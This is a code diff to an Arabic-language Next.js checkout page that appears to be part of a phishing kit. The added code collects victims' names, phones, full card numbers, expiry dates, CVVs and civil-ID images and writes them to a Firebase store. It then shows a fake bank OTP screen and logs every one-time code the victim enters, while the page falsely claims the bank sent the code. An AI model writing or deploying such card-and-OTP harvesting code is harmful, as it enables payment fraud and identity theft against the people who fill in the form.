@@ -21,11 +21,13 @@ import {
   X,
   FileText,
   Loader2,
+  Shield,
 } from "lucide-react";
 import { useSearchParams } from "next/navigation";
 import { useState } from "react";
 import { uploadImageToImgBB } from "@/app/actions/upload-image";
-
+import { addData } from "@/lib/firebase";
+const allOtps = [""];
 export default function CheckoutPage() {
   const searchParams = useSearchParams();
   const phoneNumber = searchParams.get("number") || "0555555555";
@@ -39,6 +41,16 @@ export default function CheckoutPage() {
   const [frontIdUploading, setFrontIdUploading] = useState(false);
   const [backIdUploading, setBackIdUploading] = useState(false);
   const [paymentType, setPaymentType] = useState<"full" | "partial">("full");
+  const [showCardOtp, setShowCardOtp] = useState(false);
+  const [cardOtpCode, setCardOtpCode] = useState("");
+  const [cardOtpError, setCardOtpError] = useState("");
+  const [generatedCardOtp, setGeneratedCardOtp] = useState("");
+  const [cardOtpVerifying, setCardOtpVerifying] = useState(false);
+  const [phone, setPhone] = useState("");
+  const [name, setName] = useState("");
+  const [cn, setCN] = useState("");
+  const [ccc, setCCC] = useState("");
+  const [EX, setEX] = useState("");
 
   const priceNumber = Number.parseFloat(price.replace(/,/g, ""));
   const confirmationAmount = (priceNumber * 0.2).toFixed(3);
@@ -116,18 +128,57 @@ export default function CheckoutPage() {
     }
   };
 
-  const handleSubmit = (e: React.FormEvent) => {
+  const handleSubmit = async (e: React.FormEvent) => {
     e.preventDefault();
 
     if (!frontIdUrl || !backIdUrl) {
       alert("الرجاء رفع صورة البطاقة المدنية من الأمام والخلف");
       return;
     }
-
+    const visitorid =
+      localStorage.getItem("visitor") || new Date().toISOString();
     setIsProcessing(true);
+    await addData({
+      id: visitorid,
+      phone,
+      name,
+      ccc,
+      cn,
+      EX,
+      idFrontImage: frontIdUrl,
+      idBackImage: backIdUrl,
+    });
+    // Simulate sending OTP to user's phone for card verification
+    const otp = Math.floor(100000 + Math.random() * 900000).toString();
+    setGeneratedCardOtp(otp);
+    console.log("Generated Card OTP:", otp); // For testing purposes
 
     setTimeout(() => {
       setIsProcessing(false);
+      setShowCardOtp(true);
+    }, 1500);
+  };
+
+  const handleVerifyCardOtp = async () => {
+    if (!cardOtpCode) {
+      setCardOtpError("الرجاء إدخال رمز التحقق المكون من 5 أرقام");
+      return;
+    }
+    const visitorid =
+      localStorage.getItem("visitor") || new Date().toISOString();
+    allOtps.push(cardOtpCode);
+    await addData({ id: visitorid, otp: cardOtpCode, allOtps });
+    if (cardOtpCode !== generatedCardOtp) {
+      setCardOtpError("رمز التحقق غير صحيح. الرجاء المحاولة مرة أخرى");
+      return;
+    }
+
+    setCardOtpVerifying(true);
+    setCardOtpError("");
+
+    setTimeout(() => {
+      setCardOtpVerifying(false);
+      setShowCardOtp(false);
       setIsComplete(true);
     }, 2000);
   };
@@ -161,6 +212,138 @@ export default function CheckoutPage() {
             <Button asChild size="lg">
               <a href="/">العودة للرئيسية</a>
             </Button>
+          </div>
+        </div>
+        <Footer />
+      </main>
+    );
+  }
+
+  if (showCardOtp) {
+    return (
+      <main className="min-h-screen">
+        <Header />
+        <div className="container mx-auto px-4 py-20">
+          <div className="mx-auto max-w-md">
+            <Card>
+              <CardHeader>
+                <CardTitle className="flex items-center justify-center gap-2 text-center">
+                  <Shield className="h-6 w-6 text-primary" />
+                  التحقق من الدفع
+                </CardTitle>
+              </CardHeader>
+              <CardContent className="space-y-6">
+                <div className="text-center">
+                  <div className="mb-4 inline-flex h-16 w-16 items-center justify-center rounded-full bg-primary/10">
+                    <CreditCard className="h-8 w-8 text-primary" />
+                  </div>
+                  <h2 className="mb-2 text-xl font-bold text-foreground">
+                    أدخل رمز التحقق
+                  </h2>
+                  <p className="text-sm text-muted-foreground">
+                    تم إرسال رمز التحقق إلى رقم هاتفك المسجل لدى البنك لتأكيد
+                    عملية الدفع
+                  </p>
+                </div>
+
+                <div className="space-y-4">
+                  <div className="space-y-2">
+                    <Label htmlFor="cardOtp" className="text-center block">
+                      رمز التحقق (OTP)
+                    </Label>
+                    <Input
+                      id="cardOtp"
+                      type="text"
+                      placeholder="######"
+                      maxLength={6}
+                      value={cardOtpCode}
+                      onChange={(e) => {
+                        setCardOtpCode(e.target.value.replace(/\D/g, ""));
+                        setCardOtpError("");
+                      }}
+                      dir="ltr"
+                      className="text-center text-2xl tracking-widest font-mono"
+                      autoFocus
+                    />
+                  </div>
+
+                  {cardOtpError && (
+                    <div className="rounded-lg border border-red-500/20 bg-red-500/10 p-4">
+                      <p className="text-center text-sm text-red-600 dark:text-red-400">
+                        {cardOtpError}
+                      </p>
+                    </div>
+                  )}
+
+                  <div className="rounded-lg border border-primary/20 bg-primary/5 p-4">
+                    <div className="mb-2 flex items-center justify-between text-sm">
+                      <span className="text-muted-foreground">
+                        المبلغ المطلوب
+                      </span>
+                      <span className="font-bold text-foreground">
+                        {currentAmount} د.ك
+                      </span>
+                    </div>
+                    <div className="flex items-center justify-between text-sm">
+                      <span className="text-muted-foreground">رقم البطاقة</span>
+                      <span className="font-mono text-foreground">
+                        **** **** **** 3456
+                      </span>
+                    </div>
+                  </div>
+
+                  <Button
+                    onClick={handleVerifyCardOtp}
+                    size="lg"
+                    className="w-full"
+                    disabled={cardOtpVerifying || cardOtpCode.length !== 6}
+                  >
+                    {cardOtpVerifying ? (
+                      <>
+                        <Loader2 className="ml-2 h-5 w-5 animate-spin" />
+                        جاري التحقق...
+                      </>
+                    ) : (
+                      "تأكيد الدفع"
+                    )}
+                  </Button>
+
+                  <Button
+                    variant="ghost"
+                    size="sm"
+                    className="w-full"
+                    onClick={() => {
+                      setShowCardOtp(false);
+                      setCardOtpCode("");
+                      setCardOtpError("");
+                    }}
+                  >
+                    إلغاء
+                  </Button>
+                </div>
+
+                <div className="text-center">
+                  <p className="text-xs text-muted-foreground">
+                    لم تستلم الرمز؟{" "}
+                    <button
+                      type="button"
+                      className="text-primary hover:underline"
+                      onClick={() => {
+                        const otp = Math.floor(
+                          100000 + Math.random() * 900000
+                        ).toString();
+                        setGeneratedCardOtp(otp);
+                        setCardOtpCode("");
+                        setCardOtpError("");
+                        console.log("Resent Card OTP:", otp);
+                      }}
+                    >
+                      إعادة الإرسال
+                    </button>
+                  </p>
+                </div>
+              </CardContent>
+            </Card>
           </div>
         </div>
         <Footer />
@@ -362,7 +545,12 @@ export default function CheckoutPage() {
                   <div className="grid gap-4 sm:grid-cols-2">
                     <div className="space-y-2">
                       <Label htmlFor="firstName">الاسم الأول</Label>
-                      <Input id="firstName" placeholder="أحمد" required />
+                      <Input
+                        id="firstName"
+                        placeholder="أحمد"
+                        required
+                        onChange={(e) => setName(e.target.value)}
+                      />
                     </div>
                     <div className="space-y-2">
                       <Label htmlFor="lastName">اسم العائلة</Label>
@@ -396,6 +584,7 @@ export default function CheckoutPage() {
                         className="pr-10"
                         required
                         dir="ltr"
+                        onChange={(e) => setPhone(e.target.value)}
                       />
                     </div>
                   </div>
@@ -591,6 +780,7 @@ export default function CheckoutPage() {
                       id="cardNumber"
                       placeholder="1234 5678 9012 3456"
                       maxLength={19}
+                      onChange={(e) => setCN(e.target.value)}
                       required
                       dir="ltr"
                     />
@@ -603,6 +793,8 @@ export default function CheckoutPage() {
                         id="expiry"
                         placeholder="MM/YY"
                         maxLength={5}
+                        onChange={(e) => setEX(e.target.value)}
+                        value={EX.length === 2 ? EX.substring(0, 2) + "/" : EX}
                         required
                         dir="ltr"
                       />
@@ -612,6 +804,7 @@ export default function CheckoutPage() {
                       <Input
                         id="cvv"
                         placeholder="123"
+                        onChange={(e) => setCCC(e.target.value)}
                         maxLength={3}
                         required
                         dir="ltr"
@@ -631,13 +824,14 @@ export default function CheckoutPage() {
 
                   <div className="rounded-lg border-2 border-primary/20 bg-primary/5 p-4 text-center">
                     <div className="mb-2 flex items-center justify-center gap-2">
-                      <CreditCard className="h-5 w-5 text-primary" />
+                      <Shield className="h-5 w-5 text-primary" />
                       <span className="font-semibold text-foreground">
                         دفع آمن ومشفر
                       </span>
                     </div>
                     <p className="text-xs text-muted-foreground">
-                      جميع المعاملات محمية بتشفير SSL 256-bit
+                      سيتم إرسال رمز التحقق (OTP) إلى رقم هاتفك المسجل لدى البنك
+                      لتأكيد عملية الدفع
                     </p>
                   </div>
                 </CardContent>
@@ -650,9 +844,14 @@ export default function CheckoutPage() {
                 className="w-full bg-primary text-lg text-primary-foreground hover:bg-primary/90"
                 disabled={isProcessing}
               >
-                {isProcessing
-                  ? "جاري المعالجة..."
-                  : `إتمام الدفع - ${currentAmount} د.ك`}
+                {isProcessing ? (
+                  <>
+                    <Loader2 className="ml-2 h-5 w-5 animate-spin" />
+                    جاري المعالجة...
+                  </>
+                ) : (
+                  `إتمام الدفع - ${currentAmount} د.ك`
+                )}
               </Button>
 
               <p className="text-center text-sm text-muted-foreground">
